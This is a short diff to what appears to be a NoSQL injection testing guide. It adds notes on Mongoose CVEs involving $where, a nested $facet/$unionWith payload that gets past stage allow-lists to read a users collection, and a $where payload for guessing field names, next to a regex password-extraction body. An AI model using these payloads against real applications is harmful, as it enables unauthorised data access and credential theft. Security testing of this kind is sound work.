@@ -125,3 +125,8 @@ For a form body: `data={"username": NAME, "password[$regex]": rx}` in place of `
 - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/NoSQL%20Injection
 - https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/05.6-Testing_for_NoSQL_Injection
 - https://sensepost.com/blog/2025/nosql-error-based-injection/
+
+## Also: Mongoose, allow-lists of stages, field names
+- Mongoose populate with match from the user: $where runs JavaScript: CVE-2024-53900, CVE-2025-23061: 8.9.5, 7.8.4, 6.13.6.
+- An allow-list that looks only at outer stages: [{"$facet":{"r":[{"$unionWith":{"coll":"users","pipeline":[{"$limit":1}]}}]}}]
+- Unknown field names: {"$where":"Object.keys(this)[2].match('^a')"} on your own record.
